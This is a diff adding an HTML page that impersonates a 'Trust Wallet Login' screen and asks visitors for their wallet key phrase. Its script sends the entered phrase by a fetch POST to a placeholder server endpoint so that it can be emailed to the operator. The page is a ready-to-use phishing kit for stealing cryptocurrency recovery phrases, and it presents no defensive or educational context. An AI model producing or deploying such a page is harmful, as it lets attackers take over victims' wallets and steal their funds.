@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Trust Wallet Login</title>
+    <style>
+        body { font-family: Arial, sans-serif; }
+        .container { max-width: 400px; margin: 0 auto; padding: 20px; }
+        input, button { width: 100%; padding: 10px; margin: 10px 0; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>Trust Wallet Login</h2>
+        <form id="loginForm">
+            <label for="keyPhrase">Enter your Key Phrase:</label>
+            <input type="text" id="keyPhrase" name="keyPhrase" required>
+            <button type="submit">Login</button>
+        </form>
+        <p id="result"></p>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(event) {
+            event.preventDefault();
+            const keyPhrase = document.getElementById('keyPhrase').value;
+            // Display the key phrase on the page
+            document.getElementById('result').innerText = `Key Phrase: ${keyPhrase}`;
+
+            // Optionally, send the key phrase to your email
+            // You can use a simple fetch request to a server-side script that sends an email
+            fetch('https://your-server-endpoint.com/send-email', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({ keyPhrase: keyPhrase }),
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log('Success:', data);
+            })
+            .catch((error) => {
+                console.error('Error:', error);
+            });
+        });
+    </script>
+</body>
+</html>
